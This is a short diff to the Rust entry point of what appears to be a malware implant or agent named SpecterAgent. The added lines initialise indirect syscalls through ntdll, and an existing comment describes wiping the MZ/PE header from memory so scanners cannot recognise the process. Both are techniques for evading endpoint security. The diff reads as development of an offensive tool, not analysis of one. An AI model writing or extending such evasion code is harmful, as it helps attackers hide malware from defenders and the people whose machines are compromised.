@@ -38,6 +38,9 @@ async fn main() -> anyhow::Result<()> {
     let config = SpecterConfig::from_sources(std::env::args_os(), std::env::vars_os())?;
     let mut agent = SpecterAgent::new(config)?;
 
+    // 统一原生调用层：解析 ntdll 间接 syscall 表（失败只降级，不阻断启动）。
+    let _native_ready = specter::nativecall::init();
+
     // Erase the MZ/PE signature from the module image so that memory scanners
     // cannot identify this process as a Portable Executable by its header.
     //
